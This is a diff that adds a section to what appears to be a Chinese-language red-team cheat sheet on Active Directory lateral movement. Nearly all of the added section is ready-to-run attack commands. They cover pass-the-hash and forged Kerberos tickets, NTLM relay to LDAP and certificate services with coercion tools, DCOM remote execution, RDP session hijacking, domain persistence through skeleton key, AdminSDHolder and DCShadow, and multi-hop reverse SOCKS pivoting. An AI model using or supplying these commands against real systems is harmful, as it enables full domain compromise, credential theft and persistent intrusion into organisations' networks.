@@ -226,6 +226,48 @@ ansible all -m shell -a 'id' --private-key=<KEY>
 
 自检三问：这条动作落在哪条日志上？目标有没有 EDR 会拦这个进程树？同一分钟里我打了几个账号（触发锁定/告警的阈值）？低慢小、限速、单发是纪律（细节在 `opsec` 侧）。
 
+### 补充：offensive-lateral-movement 的可执行细节
+
+**没有口令、只有 hash 时的三条升级路线（本卡 §3 之外的认证面）**
+
+```bash
+# ① Overpass-the-hash：用 hash 铸 TGT，再正常打 Kerberos
+impacket-getTGT -hashes aad3b435b51404ee:<NT_HASH> corp.local/administrator
+export KRB5CCNAME=administrator.ccache
+impacket-psexec -k -no-pass corp.local/administrator@dc01.corp.local
+# mimikatz 侧：sekurlsa::pth /user:administrator /domain:corp.local /ntlm:<NT_HASH> /run:powershell.exe
+# ② 铸服务票（Silver）：只打某一台的文件共享/服务
+impacket-getST -spn cifs/fileserver.corp.local -hashes aad3b435b51404ee:<NT_HASH> corp.local/administrator
+# ③ 票据搬运：导出→注入→直接用
+# sekurlsa::tickets /export → kerberos::ptt C:\tickets\admin_krbtgt.kirbi
+```
+
+**NTLM Relay（有主机在广播、且目标不强制 SMB 签名时最省事）**
+
+```bash
+nxc smb 10.10.10.0/24 --gen-relay-list relay_targets.txt     # 或 nmap --script smb2-security-mode -p 445
+impacket-ntlmrelayx -tf relay_targets.txt -smb2support -c "whoami > C:\\relay_proof.txt"
+impacket-ntlmrelayx -t ldaps://dc01.corp.local --shadow-credentials --shadow-target ws01$   # 打 LDAP 拿影子凭据
+impacket-ntlmrelayx -t http://ca.corp.local/certsrv/certfnsh.asp -smb2support --adcs --template DomainController  # 打 ADCS 换证书
+# 触发认证（coercion）：PetitPotam.py <LISTENER_IP> <DC_IP>｜dfscoerce.py｜printerbug.py
+# 顺手铺 Responder 收 LLMNR/NBT-NS：responder -I eth0 -A（先分析模式）→ -wFb（再投毒）
+```
+
+**DCOM 两条 CLSID（不需要落二进制）**
+
+```powershell
+$com = [activator]::CreateInstance([type]::GetTypeFromProgID("MMC20.Application","<TARGET>"))
+$com.Document.ActiveView.ExecuteShellCommand("cmd.exe",$null,"/c whoami > C:\dcom_proof.txt","7")
+$c2 = [activator]::CreateInstance([type]::GetTypeFromCLSID("9BA05972-F6A8-11CF-A442-00A0C90A8F39","<TARGET>"))
+$c2.item().Document.Application.ShellExecute("cmd.exe","/c calc.exe","C:\Windows\System32",$null,0)
+```
+
+**RDP 会话接管在非 SYSTEM 上下文里怎么做**：把自己提升到 SYSTEM 再 `tscon`——`sc create sesshijack binpath= "cmd.exe /k tscon 2 /dest:console"` + `net start sesshijack`（`query user` 先看会话 ID）；用完 `sc delete`。
+
+**域级持久面（拿到 DA 之后，不是横向本身但同一次落地）**：Golden `impacket-ticketer -nthash <KRBTGT> -domain-sid <SID> -domain corp.local administrator`；Silver `-spn cifs/<host>`；`misc::skeleton`（DC 上注入万能口令，重启失效）；AdminSDHolder `Add-DomainObjectAcl -TargetIdentity "CN=AdminSDHolder,CN=System,DC=corp,DC=local" -PrincipalIdentity <USER> -Rights All`（SDProp 60 分钟内传播）；DCShadow 双终端 `lsadump::dcshadow /object:… /push`；SID History `sid::add /sam:<USER> /new:S-1-5-21-…-512`。
+
+**多跳（双 pivot）**：`ssh -L 2222:pivot2:22 user@pivot1` 再 `ssh -L 8445:10.10.30.50:445 -p 2222 user@127.0.0.1`；chisel 链在 pivot1 上起 `chisel server --port 9001 --reverse`，pivot2 用 `chisel client pivot1:9001 R:1081:socks` 再叠一层。
+
 ## 四、升级路径
 
 | 拿到什么 | 下一步 | 交给谁 |
